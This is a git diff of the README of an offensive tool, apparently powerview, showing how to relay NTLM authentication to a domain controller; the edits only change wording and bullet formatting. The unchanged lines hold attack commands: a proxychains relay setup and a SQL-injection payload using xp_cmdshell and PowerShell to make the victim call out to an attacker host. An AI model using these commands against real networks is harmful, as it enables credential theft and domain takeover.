@@ -90,19 +90,19 @@ nt authority\system
 * Assumed you have other tunnels to forward connections (e.g SOCKS,SSF,Neo-reGeorg,...)
 * Target computer must be domain-joined
 
-Run powerview in the attacker machine with defined the `--relay`, `--relay-host` and `--relay-port`.
+- Run powerview in the attacker machine with defined the `--relay`, `--relay-host` and `--relay-port`.
 
 ```cs
 └─# proxychains4 -q powerview 10.10.10.10 --relay --relay-host 0.0.0.0 --relay-port 80 --use-ldap
 ```
 
-Exploit the SQL Injection and ensure to include `-UseDefaultCredentials`.
+- Exploit the SQL Injection and ensure to include `-UseDefaultCredentials`.
 
 ```cs
 1');EXEC xp_cmdshell "powershell.exe -c iwr -UseDefaultCredentials http://<VPS_IP>/abc";--
 ```
 
-The result, we are able to authenticate to `DC`
+- The result, you successfully authenticate to `DC`
 
 ```cs
 └─# proxychains4 -q powerview 10.10.10.10 --relay --relay-port 80 --use-ldap
